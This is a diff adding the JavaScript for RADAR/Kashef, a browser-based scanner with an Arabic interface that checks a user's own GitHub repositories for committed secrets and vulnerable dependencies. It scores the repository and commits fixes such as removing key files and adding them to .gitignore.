+      test: p => /(^|\/)\.env(\.[\w-]+)?$/.test(p) && !/\.(example|sample|template|dist|defaults?)$/i.test(p),
+      deleteFix: true },
+    { id: 'keystore-file', cat: 'secrets', sev: 'high',
+      title: 'ملف مفاتيح / شهادة مرفوع في الريبو',
+      why: 'ملفات keystore و p12 و pem بتستخدم للتوقيع أو التشفير — مكانها مش الريبو.',
+      fix: 'امسحه من الريبو وضيفه لـ .gitignore، وخزّنه في GitHub Secrets لو محتاجه في البيلد.',
+      test: p => /\.(jks|keystore|p12|pfx|pem|key|mobileprovision|p8)$/i.test(p) && !/(^|\/)(test|fixtures?)\//i.test(p) && !/\.pub\.pem$|public/i.test(p),
+      deleteFix: true },
+    { id: 'key-properties', cat: 'secrets', sev: 'medium',
+      title: 'key.properties مرفوع في الريبو',
+      why: 'الملف ده فيه باسوردات توقيع التطبيق.',
+      fix: 'ضيفه لـ .gitignore وامسحه من الريبو.',
+      test: p => /(^|\/)key\.properties$/.test(p), deleteFix: true },
+    { id: 'sqlite-file', cat: 'secrets', sev: 'medium',
+      title: 'ملف قاعدة بيانات مرفوع في الريبو',
+      why: 'ممكن يكون فيه بيانات عملاء أو باسوردات حقيقية.',
+      fix: 'امسحه من الريبو لو فيه بيانات حقيقية.',
+      test: p => /\.(sqlite3?|db)$/i.test(p) && !/(^|\/)(assets?|fixtures?|test)\//i.test(p) },
+  ];
+
+
+  const OBF = { id: 'obfuscated-secret', cat: 'secrets', sev: 'critical',
+    title: 'مفتاح سري متخبّي (base64 / متقسم) في الكود',
+    why: 'تقسيم المفتاح أو تشفيره بـ base64 مش حماية — أي حد يفك التطبيق أو يقرا الكود يرجّعه في ثانية، وأدوات الفحص العادية مبتشوفهوش.',
+    fix: 'اعتبر المفتاح محروق: غيّره من لوحة الخدمة، وخلّي الكود اللي محتاجه على السيرفر بس ويقراه من متغير بيئة.' };
+  const SECRET_RULES = () => RULES.filter(r => r.secret === 1 && r.re && r.id !== 'google-key');
+  function b64(s) {
+    try {
+      if (s.length < 16 || s.length % 4 === 1) return null;
+      const t = typeof atob === 'function' ? atob(s.replace(/-/g, '+').replace(/_/g, '/')) : null;
+      return t && /^[\x20-\x7e]{12,}$/.test(t) ? t : null;
+    } catch (e) { return null; }
+  }
+  function hiddenSecrets(text) {
+    const cands = [];
+    const arr = /\[\s*((?:["'][A-Za-z0-9+/=_-]{2,}["']\s*,\s*)+["'][A-Za-z0-9+/=_-]{2,}["'])\s*,?\s*\]/g;
+    let m;
+    while ((m = arr.exec(text))) cands.push({ off: m.index, s: m[1].match(/["']([^"']+)["']/g).map(x => x.slice(1, -1)).join('') });
+    const one = /["'`]([A-Za-z0-9+/]{20,}={0,2})["'`]/g;
+    while ((m = one.exec(text))) cands.push({ off: m.index, s: m[1] });
+    const cat = /["']([A-Za-z0-9+/=]{4,})["']\s*\+\s*["']([A-Za-z0-9+/=]{4,})["'](?:\s*\+\s*["']([A-Za-z0-9+/=]{4,})["'])?(?:\s*\+\s*["']([A-Za-z0-9+/=]{4,})["'])?/g;
+    while ((m = cat.exec(text))) cands.push({ off: m.index, s: m.slice(1).filter(Boolean).join('') });
+    const out = [];
+    for (const c of cands) {
+      const d = b64(c.s);
+      const plain = c.s;
+      for (const v of [d, plain]) {
+        if (!v) continue;
+        const hit = SECRET_RULES().find(r => r.re.test(v));
+        if (hit && !(v === plain && hit.re.test(text.slice(c.off, c.off + plain.length + 4)))) { out.push({ off: c.off, decoded: v, via: v === d ? 'base64' : 'split', rule: hit }); break; }
+      }
+    }
+    return out;
+  }
+
+  /* ---------- الفحص ---------- */
+  function lineIndex(text) {
+    const starts = [0];
+    for (let i = 0; i < text.length; i++) if (text.charCodeAt(i) === 10) starts.push(i + 1);
+    return starts;
+  }
+  function lineOf(starts, off) {
+    let lo = 0, hi = starts.length - 1;
+    while (lo < hi) { const mid = (lo + hi + 1) >> 1; if (starts[mid] <= off) lo = mid; else hi = mid - 1; }
+    return lo;
+  }
+  function lineAt(text, starts, i) {
+    const s = starts[i], e = i + 1 < starts.length ? starts[i + 1] - 1 : text.length;
+    let line = text.slice(s, e);
+    return line.endsWith('\r') ? line.slice(0, -1) : line;
+  }
+  const isComment = l => /^\s*(\/\/|#(?!include|!)|\*|\/\*|<!--|--)/.test(l);
+
+  function scanFile(path, text) {
+    const out = [];
+    if (/\0/.test(text.slice(0, 2000))) return out;
+    const starts = lineIndex(text);
+    const test = isTestPath(path);
+    const rules = RULES.filter(r => (!r.files || r.files.test(path)) && !(r.cat === 'secrets' && R.noSecretScan.test(path)));
+    if (!rules.length) return out;
+    const lines = [];
+    for (let i = 0; i < starts.length; i++) lines.push(lineAt(text, starts, i));
+
+    const push = (rule, sev, i, m, offStart, offEnd, matchText) => {
+      const line = lines[i];
+      let fix = null;
+      const f = rule.fix_;
+      if (f) {
+        if (f.mto) {
+          const repl = f.mto(m);
+          if (repl != null && repl !== matchText) fix = { start: offStart, end: offEnd, from: matchText, to: repl, safe: f.safe, note: f.note };
+        } else {
+          const nl = f.to(m, line);
+          if (nl != null && nl !== line) fix = { start: starts[i], end: starts[i] + line.length, from: line, to: nl, safe: f.safe, note: f.note };
+        }
+      }
+      let snippetLine = line;
+      if (rule.secret === 1) snippetLine = line.replace(matchText, mask(matchText));
+      if (rule.secret === 2 && m[2]) snippetLine = line.replace(m[2], mask(m[2]));
+      const ctxFrom = Math.max(0, i - 2), ctxTo = Math.min(lines.length - 1, i + 2);
+      const snippet = [];
+      for (let k = ctxFrom; k <= ctxTo; k++) snippet.push({ n: k + 1, t: (k === i ? snippetLine : lines[k]).slice(0, 300), hit: k === i });
+      out.push({ rule: rule.id, cat: rule.cat, sev: test ? downgrade(sev) : sev, file: path, line: i + 1, test, snippet, fix });
+    };
+
+    for (const rule of rules) {
+      if (rule.re) {
+        const re = rule.re;
+        for (let i = 0; i < lines.length; i++) {
+          const line = lines[i];
+          if (line.length > 2000) continue;
+          if (rule.cat !== 'secrets' && rule.cat !== 'firebase' && isComment(line)) continue;
+          const m = re.exec(line);
+          if (!m) continue;
+          let sev = rule.sev;
+          if (rule.when) {
+            const r = rule.when(m, line, { path, text, offset: starts[i] + m.index });
+            if (r === false) continue;
+            if (typeof r === 'string') sev = r;
+          }
+          push(rule, sev, i, m, starts[i] + m.index, starts[i] + m.index + m[0].length, m[0]);
+        }
+      } else if (rule.mre) {
+        const re = rx(rule.mre, 'g');
+        let m;
+        while ((m = re.exec(text))) {
+          let sev = rule.sev;
+          if (rule.when) {
+            const r = rule.when(m, '', { path, text, offset: m.index });
+            if (r === false) continue;
+            if (typeof r === 'string') sev = r;
+          }
+          // السطر اللي فيه نهاية الكلمة المهمة أوضح من أول التاج
+          push(rule, sev, lineOf(starts, m.index), m, m.index, m.index + m[0].length, m[0]);
+          if (m[0].length === 0) re.lastIndex++;
+        }
+      }
+    }
+    if (R.code.test(path) && !R.noSecretScan.test(path)) {
+      for (const h of hiddenSecrets(text)) {
+        const i = lineOf(starts, h.off);
+        const snippet = [];
+        for (let k = Math.max(0, i - 1); k <= Math.min(lines.length - 1, i + 2); k++) snippet.push({ n: k + 1, t: lines[k].slice(0, 300), hit: k === i });
+        snippet.push({ n: '→', t: (h.via === 'base64' ? 'بعد فك base64: ' : 'بعد تجميع الأجزاء: ') + mask(h.decoded) + '  (' + h.rule.title + ')', hit: true });
+        out.push({ rule: 'obfuscated-secret', cat: 'secrets', sev: test ? 'high' : 'critical', file: path, line: i + 1, test, snippet, fix: null });
+      }
+    }
+    return out;
+  }
+  const downgrade = s => SEV_ORDER[Math.min(3, SEV_ORDER.indexOf(s) + 1)];
+
+  function scanPaths(paths) {
+    const out = [];
+    for (const p of paths) {
+      if (SKIP_DIR.test(p)) continue;
+      for (const r of FILE_RULES) if (r.test(p)) out.push({
+        rule: r.id, cat: r.cat, sev: r.sev, file: p, line: 0, test: isTestPath(p), snippet: [],
+        fix: r.deleteFix ? { del: true, safe: false, note: 'الملف هيتمسح من الريبو ويتضاف لـ .gitignore — لسه موجود في تاريخ الـ commits، فلازم تغيّر الأسرار اللي فيه.' } : null,
+      });
+    }
+    return out;
+  }
+
+  function detectPlatforms(paths) {
+    const has = re => paths.some(p => re.test(p));
+    const list = [];
+    if (has(/(^|\/)pubspec\.yaml$/)) list.push('Flutter');
+    if (has(/AndroidManifest\.xml$|(^|\/)build\.gradle(\.kts)?$/)) list.push('Android');
+    if (has(/Info\.plist$|\.xcodeproj\/|\.swift$/)) list.push('iOS');
+    if (has(/\.(html?|jsx|tsx|vue|svelte)$/) || has(/(^|\/)package\.json$/)) list.push('Web');
+    if (has(/(^|\/)(firebase\.json|firestore\.rules|database\.rules\.json|storage\.rules)$|google-services\.json$|GoogleService-Info\.plist$/)) list.push('Firebase');
+    if (has(/\.php\d?$|(^|\/)(server|app|index)\.(js|ts)$|requirements\.txt$|manage\.py$|go\.mod$/)) list.push('Backend');
+    return list;
+  }
+
+  /* ---------- المكتبات ---------- */
+  const cleanVer = v => { const m = String(v || '').match(/\d+(\.\d+){0,3}([-+][\w.]+)?/); return m ? m[0] : null; };
+  function parseDeps(files) {
+    const deps = new Map();
+    const add = (eco, name, version, source, direct) => {
+      const v = cleanVer(version);
+      if (!name || !v) return;
+      const k = eco + '|' + name + '|' + v;
+      if (!deps.has(k)) deps.set(k, { eco, name, version: v, source, direct: !!direct });
+      else if (direct) deps.get(k).direct = true;
+    };
+    const directNpm = new Map(), directPub = new Map();
+    for (const [path, text] of files) {
+      try {
+        if (/(^|\/)package\.json$/.test(path) && !SKIP_DIR.test(path)) {
+          const j = JSON.parse(text);
+          for (const sec of ['dependencies', 'devDependencies']) for (const [n, v] of Object.entries(j[sec] || {})) directNpm.set(n, { v, path });
+        } else if (/(^|\/)pubspec\.yaml$/.test(path)) {
+          let inDeps = false;
+          for (const l of text.split(/\r?\n/)) {
+            if (/^(dependencies|dev_dependencies):/.test(l)) { inDeps = true; continue; }
+            if (/^\S/.test(l)) inDeps = false;
+            const m = inDeps && l.match(/^ {2}([a-z0-9_]+):\s*["']?([\^~>=<\d][^"'#\s]*)/);
+            if (m) directPub.set(m[1], { v: m[2], path });
+          }
+        }
+      } catch (e) { /* ملف مش مظبوط — نكمل */ }
+    }
+    let npmLock = false, pubLock = false;
+    for (const [path, text] of files) {
+      try {
+        if (/(^|\/)package-lock\.json$/.test(path) && !SKIP_DIR.test(path)) {
+          npmLock = true;
+          const j = JSON.parse(text);
+          if (j.packages) {
+            for (const [k, v] of Object.entries(j.packages)) {
+              if (!k) continue;
+              const name = k.split('node_modules/').pop();
+              add('npm', name, v.version, path, k.split('node_modules/').length === 2 && directNpm.has(name));
+            }
+          } else if (j.dependencies) {
+            const walk = (d, top) => { for (const [n, v] of Object.entries(d)) { add('npm', n, v.version, path, top && directNpm.has(n)); if (v.dependencies) walk(v.dependencies, false); } };
+            walk(j.dependencies, true);
+          }
+        } else if (/(^|\/)pubspec\.lock$/.test(path)) {
+          pubLock = true;
+          const re = /^ {2}([a-z0-9_]+):\n((?: {4}.*\n| {6}.*\n)+)/gm;
+          let m;
+          while ((m = re.exec(text.replace(/\r/g, '') + '\n'))) {
+            if (!/source:\s*hosted/.test(m[2])) continue;
+            const v = m[2].match(/version:\s*"([^"]+)"/);
+            if (v) add('Pub', m[1], v[1], path, directPub.has(m[1]));
+          }
+        } else if (/(^|\/)requirements\.txt$/.test(path)) {
+          for (const l of text.split(/\r?\n/)) { const m = l.match(/^\s*([A-Za-z0-9_.\-\[\]]+?)(\[[^\]]*\])?\s*==\s*([\w.]+)/); if (m) add('PyPI', m[1].toLowerCase(), m[3], path, true); }
+        } else if (/(^|\/)composer\.lock$/.test(path)) {
+          const j = JSON.parse(text);
+          for (const p of [...(j.packages || []), ...(j['packages-dev'] || [])]) add('Packagist', p.name, String(p.version).replace(/^v/, ''), path, false);
+        } else if (/(^|\/)build\.gradle(\.kts)?$/.test(path)) {
+          const re = /\b(?:implementation|api|compileOnly|runtimeOnly|kapt|ksp|classpath|testImplementation)\s*\(?\s*["']([\w.\-]+):([\w.\-]+):(\d[\w.\-]*)["']/g;
+          let m; while ((m = re.exec(text))) add('Maven', m[1] + ':' + m[2], m[3], path, true);
+        } else if (/(^|\/)go\.mod$/.test(path)) {
+          const re = /^\s*(?:require\s+)?([\w.\-]+\.[\w.\-\/]+)\s+v(\d[\w.\-+]*)/gm;
+          let m; while ((m = re.exec(text))) add('Go', m[1], m[2], path, true);
+        }
+      } catch (e) { /* نكمل */ }
+    }
+    if (!npmLock) for (const [n, d] of directNpm) add('npm', n, d.v, d.path, true);
+    if (!pubLock) for (const [n, d] of directPub) add('Pub', n, d.v, d.path, true);
+    const list = [...deps.values()];
+    for (const d of list) {
+      const src = d.eco === 'npm' ? directNpm.get(d.name) : d.eco === 'Pub' ? directPub.get(d.name) : null;
+      if (src) { d.manifest = src.path; d.direct = true; }
+      else if (d.eco === 'PyPI') d.manifest = d.source;
+    }
+    // المباشرة الأول، وحد أقصى عشان الطلب يفضل خفيف
+    return list.sort((a, b) => b.direct - a.direct).slice(0, 1500);
+  }
+
+  function cmpVer(a, b) {
+    const pa = String(a).split(/[.\-+]/), pb = String(b).split(/[.\-+]/);
+    for (let i = 0; i < Math.max(pa.length, pb.length); i++) {
+      const x = pa[i] ?? '0', y = pb[i] ?? '0';
+      const nx = /^\d+$/.test(x), ny = /^\d+$/.test(y);
+      if (nx && ny) { if (+x !== +y) return +x - +y; }
+      else if (x !== y) return nx ? 1 : ny ? -1 : x < y ? -1 : 1;
+    }
+    return 0;
+  }
+  function osvSeverity(v) {
+    const s = String(v?.database_specific?.severity || '').toUpperCase();
+    if (s === 'CRITICAL') return 'critical';
+    if (s === 'HIGH') return 'high';
+    if (s === 'MODERATE' || s === 'MEDIUM') return 'medium';
+    if (s === 'LOW') return 'low';
+    const score = (v?.severity || []).map(x => parseFloat(String(x.score).match(/^\d+(\.\d+)?$/)?.[0])).find(n => !isNaN(n));
+    if (score >= 9) return 'critical'; if (score >= 7) return 'high'; if (score >= 4) return 'medium'; if (score > 0) return 'low';
+    return 'medium';
+  }
+  function fixedVersion(vuln, dep) {
+    const fixed = [];
+    for (const a of vuln.affected || []) {
+      if (a.package && a.package.name !== dep.name) continue;
+      for (const r of a.ranges || []) for (const e of r.events || []) if (e.fixed) fixed.push(e.fixed);
+    }
+    const above = fixed.filter(f => cmpVer(f, dep.version) > 0).sort(cmpVer);
+    return above[0] || null;
+  }
+
+  // تعديل رقم النسخة في ملف المكتبات
+  function depBumpFix(dep, fixedVer, text) {
+    if (!dep.manifest || !fixedVer || !text) return null;
+    const starts = lineIndex(text);
+    const esc = dep.name.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+    let re, to;
+    if (dep.eco === 'npm') { re = new RegExp('("' + esc + '"\\s*:\\s*")([\\^~]?)([^"]+)(")'); to = m => m[1] + (m[2] || '^') + fixedVer + m[4]; }
+    else if (dep.eco === 'Pub') { re = new RegExp('^(  ' + esc + ':\\s*["\']?)([\\^~]?)([^"\'#\\s]+)'); to = m => m[1] + (m[2] || '^') + fixedVer; }
+    else if (dep.eco === 'PyPI') { re = new RegExp('^(\\s*' + esc + '(\\[[^\\]]*\\])?\\s*==\\s*)([\\w.]+)', 'i'); to = m => m[1] + fixedVer; }
+    else return null;
+    for (let i = 0; i < starts.length; i++) {
+      const line = lineAt(text, starts, i);
+      const m = line.match(re);
+      if (m) return { start: starts[i], end: starts[i] + line.length, from: line, to: line.replace(re, () => to(m)), safe: false,
+        note: dep.eco === 'npm' ? 'بعد الـ Merge شغّل npm install عشان package-lock يتحدّث.' : dep.eco === 'Pub' ? 'شغّل flutter pub get وجرّب البيلد.' : 'ثبّت النسخة الجديدة وجرّب.' };
+    }
+    return null;
+  }
+
+  /* ---------- التقييم ---------- */
+  function score(findings) {
+    const seen = new Map();
+    let pen = 0;
+    for (const f of findings) {
+      const k = f.rule + '|' + f.file;
+      const n = (seen.get(k) || 0) + 1; seen.set(k, n);
+      if (n > 3) continue;
+      pen += SEV[f.sev].w * (f.test ? 0.5 : 1);
+    }
+    let s = Math.max(0, Math.round(100 - pen));
+    const crit = findings.some(f => f.sev === 'critical' && !f.test);
+    const high = findings.some(f => f.sev === 'high' && !f.test);
+    if (crit) s = Math.min(s, 39); else if (high) s = Math.min(s, 69);
+    const grade = s >= 90 ? 'A' : s >= 75 ? 'B' : s >= 60 ? 'C' : s >= 40 ? 'D' : 'F';
+    return { score: s, grade };
+  }
+
+  /* ---------- تطبيق الإصلاحات ---------- */
+  // fixes: [{file, start, end, to}] | [{file, del:true}] — بيرجع Map(path → محتوى جديد | null للحذف)
+  function applyFixes(fileTexts, fixes) {
+    const byFile = new Map();
+    for (const f of fixes) { if (!byFile.has(f.file)) byFile.set(f.file, []); byFile.get(f.file).push(f); }
+    const result = new Map(), skipped = [];
+    const ignoreAdds = [];
+    for (const [file, list] of byFile) {
+      if (list.some(f => f.del)) { result.set(file, null); ignoreAdds.push(file); continue; }
+      let text = fileTexts.get(file);
+      if (text == null) { skipped.push(...list); continue; }
+      const sorted = [...list].sort((a, b) => b.start - a.start);
+      let lastStart = Infinity;
+      for (const f of sorted) {
+        if (f.end > lastStart || text.slice(f.start, f.end) !== f.from) { skipped.push(f); continue; }
+        text = text.slice(0, f.start) + f.to + text.slice(f.end);
+        lastStart = f.start;
+      }
+      if (text !== fileTexts.get(file)) result.set(file, text);
+    }
+    if (ignoreAdds.length) {
+      const gi = result.get('.gitignore') ?? fileTexts.get('.gitignore') ?? '';
+      const have = new Set(gi.split(/\r?\n/).map(s => s.trim().replace(/^\//, '')));
+      const add = [];
+      for (const p of ignoreAdds) {
+        const base = p.split('/').pop();
+        const entry = /^\.env/.test(base) ? '.env*' : /\.(jks|keystore)$/.test(base) ? '*.' + base.split('.').pop() : p;
+        if (!have.has(entry) && !have.has(p) && !add.includes(entry)) add.push(entry);
+      }
+      if (add.includes('.env*')) add.push('!.env.example');
+      if (add.length) result.set('.gitignore', (gi && !gi.endsWith('\n') ? gi + '\n' : gi) + '\n# أضافها RADAR — ملفات سرية\n' + add.join('\n') + '\n');
+    }
+    return { changes: result, skipped };
+  }
+
+  function parseRepoInput(input) {
+    const s = String(input || '').trim().replace(/\.git$/, '').replace(/\/+$/, '');
+    let m = s.match(/^(?:https?:\/\/)?(?:www\.)?github\.com\/([\w.-]+)\/([\w.-]+)(?:\/(?:tree|blob)\/([^/]+)(?:\/(.*))?)?$/i);
+    if (m) return { owner: m[1], repo: m[2], ref: m[3] ? decodeURIComponent(m[3]) : null, sub: m[4] ? decodeURIComponent(m[4]) : '' };
+    m = s.match(/^([\w.-]+)\/([\w.-]+)$/);
+    if (m) return { owner: m[1], repo: m[2], ref: null, sub: '' };
+    m = s.match(/^git@github\.com:([\w.-]+)\/([\w.-]+)$/);
+    if (m) return { owner: m[1], repo: m[2], ref: null, sub: '' };
+    return null;
+  }
+
+  const ruleById = id => id === OBF.id ? OBF : RULES.find(r => r.id === id) || FILE_RULES.find(r => r.id === id);
+  return { SEV, SEV_ORDER, CATS, RULES, FILE_RULES, ruleById, shouldFetch, scanFile, scanPaths, detectPlatforms,
+    parseDeps, osvSeverity, fixedVersion, depBumpFix, cmpVer, score, applyFixes, parseRepoInput, isTestPath, mask };
+})();
+if (typeof module !== 'undefined') module.exports = Kashef;
+
+</script>
+<script>
+{
+  'use strict';
+  const K = Kashef;
+  const OWNER = 'malikelbialy';            // RADAR شغال للحساب ده بس
+  const API = 'https://api.github.com';
+  const OSV = 'https://api.osv.dev/v1';
+  const MAX_FILES = 2500;
+  const SEV_C = { critical: 'var(--red)', high: 'var(--high)', medium: 'var(--med)', low: 'var(--low)' };
+  const $ = id => document.getElementById(id);
+  const esc = s => String(s ?? '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+  const store = { get(k) { try { return sessionStorage.getItem(k) || localStorage.getItem(k); } catch (e) { return null; } },
+    set(k, v, keep) { try { (keep ? localStorage : sessionStorage).setItem(k, v); } catch (e) {} },
+    del(k) { try { sessionStorage.removeItem(k); localStorage.removeItem(k); } catch (e) {} } };
+
+  let token = null, me = null, S = null; // S = حالة الفحص الحالي
+  const sevOn = { critical: true, high: true, medium: true, low: true };
+
+  /* ---------- GitHub ---------- */
+  class GhError extends Error { constructor(msg, status) { super(msg); this.status = status; } }
+  async function gh(path, opt = {}) {
+    let res;
+    try {
+      res = await fetch(API + path, { ...opt, headers: { Accept: 'application/vnd.github+json', 'X-GitHub-Api-Version': '2022-11-28', Authorization: 'Bearer ' + token, ...(opt.body ? { 'Content-Type': 'application/json' } : {}), ...(opt.headers || {}) } });
+    } catch (e) { throw new GhError('مفيش اتصال بـ GitHub — اتأكد من النت وجرّب تاني.', 0); }
+    if (res.ok) return opt.raw ? res : res.status === 204 ? null : res.json();
+    let body = {}; try { body = await res.json(); } catch (e) {}
+    const m = body.message || '';
+    if (res.status === 401) throw new GhError('التوكن مش شغال أو انتهى — اعمل توكن جديد.', 401);
+    if (res.status === 403 && res.headers.get('x-ratelimit-remaining') === '0') {
+      const t = new Date(+res.headers.get('x-ratelimit-reset') * 1000);
+      throw new GhError('وصلت للحد المسموح من طلبات GitHub. جرّب تاني الساعة ' + t.toLocaleTimeString('ar-EG', { hour: 'numeric', minute: '2-digit' }) + '.', 403);
+    }
+    if (res.status === 403 || (res.status === 404 && opt.method && opt.method !== 'GET')) throw new GhError('التوكن معندوش صلاحية الكتابة على الريبو ده. فعّل Contents: Read and write في التوكن.' + (m ? ' (' + m + ')' : ''), 403);
+    if (res.status === 404) throw new GhError('الريبو ده مش موجود أو التوكن مش شايفه.', 404);
+    if (res.status === 409) throw new GhError('الريبو فاضي — مفيش كود نفحصه.', 409);
+    if (res.status === 422 && /fast forward/i.test(m)) throw new GhError('حد رفع تعديلات على الـ branch بعد الفحص. افحص تاني الأول عشان منمسحش شغله.', 422);
+    if (res.status === 422 && /protected/i.test(m)) throw new GhError('الـ branch ده محمي (Branch protection) ومينفعش الرفع المباشر عليه.', 422);
+    throw new GhError('GitHub رجّع خطأ ' + res.status + (m ? ': ' + m : ''), res.status);
+  }
+  const enc = p => p.split('/').map(encodeURIComponent).join('/');
+  async function blobText(owner, repo, sha) {
+    const res = await gh(`/repos/${owner}/${repo}/git/blobs/${sha}`, { raw: true, headers: { Accept: 'application/vnd.github.raw' } });
+    const buf = new Uint8Array(await res.arrayBuffer());
+    for (let i = 0; i < Math.min(buf.length, 4000); i++) if (buf[i] === 0) return null; // ملف binary
+    return new TextDecoder('utf-8').decode(buf);
+  }
+  async function pool(items, n, fn) {
+    let i = 0;
+    const run = async () => { while (i < items.length) { const k = i++; await fn(items[k], k); } };
+    await Promise.all(Array.from({ length: Math.min(n, items.length) }, run));
+  }
+
+  /* ---------- الدخول ---------- */
+  function show(id, on) { $(id).hidden = !on; }
+  function showErr(id, msg) { $(id).textContent = msg; show(id, !!msg); }
+
+  async function signIn(t, keep) {
+    token = t;
+    const u = await gh('/user');
+    if (String(u.login).toLowerCase() !== OWNER) { token = null; throw new GhError('التوكن ده بتاع حساب ' + u.login + ' — RADAR شغال لحساب ' + OWNER + ' بس.', 403); }
+    me = u;
+    store.set('radar.t', t, keep);
+    $('avatar').src = u.avatar_url + '&s=56';
+    $('login').textContent = u.login;
+    show('who', true); show('gate', false); show('scanBox', true);
+    loadRepos();
+  }
+  $('gateForm').addEventListener('submit', async e => {
+    e.preventDefault();
+    const t = $('token').value.trim();
+    if (!/^(gh[pousr]_|github_pat_)[A-Za-z0-9_]{20,}$/.test(t)) return showErr('gateErr', 'ده مش شكل توكن GitHub — لازم يبدأ بـ github_pat_ أو ghp_');
+    showErr('gateErr', ''); $('gateBtn').disabled = true; $('gateBtn').textContent = 'بنتأكد من التوكن…';
+    try { await signIn(t, $('remember').checked); $('token').value = ''; }
+    catch (err) { showErr('gateErr', err.message); }
+    finally { $('gateBtn').disabled = false; $('gateBtn').textContent = 'دخول'; }
+  });
+  $('logout').addEventListener('click', () => {
+    store.del('radar.t'); token = null; me = null; S = null;
+    ['who', 'scanBox', 'prog', 'report', 'dock'].forEach(id => show(id, false)); show('gate', true);
+  });
+
+  async function loadRepos() {
+    try {
+      const repos = await gh('/user/repos?per_page=100&sort=pushed&affiliation=owner,collaborator,organization_member');
+      const mine = repos.filter(r => r.permissions?.push);
+      $('repoList').innerHTML = mine.map(r => `<option value="https://github.com/${esc(r.full_name)}">`).join('');
+      $('recent').innerHTML = mine.slice(0, 8).map(r => `<button class="chip" type="button" data-r="${esc(r.full_name)}"><span class="mono">${esc(r.name)}</span>${r.private ? ' · خاص' : ''}</button>`).join('');
+    } catch (e) { /* القائمة مجرد اختصار */ }
+  }
+  $('recent').addEventListener('click', e => {
+    const b = e.target.closest('[data-r]'); if (!b) return;
+    $('repo').value = 'https://github.com/' + b.dataset.r; $('branch').value = '';
+    $('scanForm').requestSubmit();
+  });
+
+  /* ---------- التقدم ---------- */
+  const STEPS = ['قراءة الريبو', 'تحميل الملفات', 'فحص الكود', 'فحص المكتبات'];
+  function prog(i, note, frac) {
+    $('steps').innerHTML = STEPS.map((s, k) => `<li class="${k < i ? 'done' : k === i ? 'run' : ''}"><span>${s}</span><span class="n mono">${k === i && note ? esc(note) : ''}</span></li>`).join('');
+    $('meter').style.width = Math.round(((i + (frac || 0)) / STEPS.length) * 100) + '%';
+  }
+
+  /* ---------- الفحص ---------- */
+  $('scanForm').addEventListener('submit', async e => {
+    e.preventDefault();
+    showErr('scanErr', '');
+    const p = K.parseRepoInput($('repo').value);
+    if (!p) return showErr('scanErr', 'اكتب لينك ريبو زي https://github.com/malikelbialy/cafe');
+    if ($('branch').value.trim()) p.ref = $('branch').value.trim();
+    $('scanBtn').disabled = true;
+    show('report', false); show('dock', false); show('prog', true);
+    const t0 = performance.now();
+    try { await scan(p); S.ms = performance.now() - t0; render(); show('report', true); $('report').scrollIntoView({ block: 'start' }); }
+    catch (err) { showErr('scanErr', err.message); }
+    finally { show('prog', false); $('scanBtn').disabled = false; }
+  });
+
+  async function scan(p) {
+    prog(0);
+    const info = await gh(`/repos/${p.owner}/${p.repo}`);
+    if (!info.permissions?.push) throw new GhError('ده مش ريبو ليك — RADAR بيفحص ويصلّح الريبوهات اللي عندك صلاحية تعدّل فيها بس.', 403);
+    const ref = p.ref || info.default_branch;
+    const commit = await gh(`/repos/${info.owner.login}/${info.name}/commits/${encodeURIComponent(ref)}`);
+    let isBranch = false;
+    try { await gh(`/repos/${info.owner.login}/${info.name}/branches/${encodeURIComponent(ref)}`); isBranch = true; } catch (e) { if (e.status !== 404) throw e; }
+    const tree = await gh(`/repos/${info.owner.login}/${info.name}/git/trees/${commit.commit.tree.sha}?recursive=1`);
+    const sub = p.sub ? p.sub.replace(/\/$/, '') + '/' : '';
+    const blobs = tree.tree.filter(x => x.type === 'blob' && (!sub || x.path.startsWith(sub)));
+    const paths = blobs.map(b => b.path);
+    S = { owner: info.owner.login, repo: info.name, priv: info.private, ref, isBranch, sha: commit.sha, treeSha: commit.commit.tree.sha, sub,
+      modes: new Map(blobs.map(b => [b.path, b.mode])), texts: new Map(), findings: [], notes: [], selected: new Set(), deps: [] };
+    if (tree.truncated) S.notes.push('الريبو كبير جدًا وGitHub رجّع جزء من الملفات بس — افحص فولدر معيّن بلينك /tree/branch/folder.');
+
+    let want = blobs.filter(b => K.shouldFetch(b.path, b.size || 0));
+    want.sort((a, b) => (/(package|pubspec)/.test(b.path) - /(package|pubspec)/.test(a.path)) || a.size - b.size);
+    if (want.length > MAX_FILES) { S.notes.push(`الريبو فيه ${want.length} ملف كود — اتفحص أول ${MAX_FILES} بس.`); want = want.slice(0, MAX_FILES); }
+    let done = 0, failed = 0;
+    prog(1, `0 / ${want.length}`, 0);
+    await pool(want, 8, async b => {
+      try { const t = await blobText(S.owner, S.repo, b.sha); if (t != null) S.texts.set(b.path, t); }
+      catch (e) { if (e.status === 401 || e.status === 403) throw e; failed++; }
+      done++;
+      if (done % 5 === 0 || done === want.length) prog(1, `${done} / ${want.length}`, done / Math.max(1, want.length));
+    });
+    if (failed) S.notes.push(`${failed} ملف مقدرناش ننزّلهم واتسابوا.`);
+
+    prog(2);
+    S.findings.push(...K.scanPaths(paths));
+    let n = 0;
+    for (const [path, text] of S.texts) {
+      S.findings.push(...K.scanFile(path, text));
+      if (++n % 60 === 0) { prog(2, `${n} / ${S.texts.size}`, n / S.texts.size); await new Promise(r => setTimeout(r)); }
+    }
+    S.platforms = K.detectPlatforms(paths);
+    S.fileCount = S.texts.size;
+
+    if ($('osv').checked) {
+      prog(3);
+      try { await scanDeps(); }
+      catch (e) { S.notes.push('فحص المكتبات مكملش (' + e.message + ') — باقي التقرير سليم.'); }
+    }
+    S.findings.forEach((f, i) => { f.i = i; if (f.fix?.safe) S.selected.add(i); });
+    S.result = K.score(S.findings);
+  }
+
+  async function osvPost(path, body) {
+    const r = await fetch(OSV + path, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body) });
+    if (!r.ok) throw new Error('OSV ' + r.status);
+    return r.json();
+  }
+  async function scanDeps() {
+    const deps = K.parseDeps(S.texts);
+    S.depCount = deps.length;
+    if (!deps.length) return;
+    const hits = [];
+    for (let i = 0; i < deps.length; i += 500) {
+      const chunk = deps.slice(i, i + 500);
+      const r = await osvPost('/querybatch', { queries: chunk.map(d => ({ package: { name: d.name, ecosystem: d.eco }, version: d.version })) });
+      (r.results || []).forEach((x, k) => { if (x.vulns?.length) hits.push({ dep: chunk[k], ids: x.vulns.map(v => v.id) }); });
+      prog(3, `${Math.min(i + 500, deps.length)} / ${deps.length}`, Math.min(1, (i + 500) / deps.length) * 0.5);
+    }
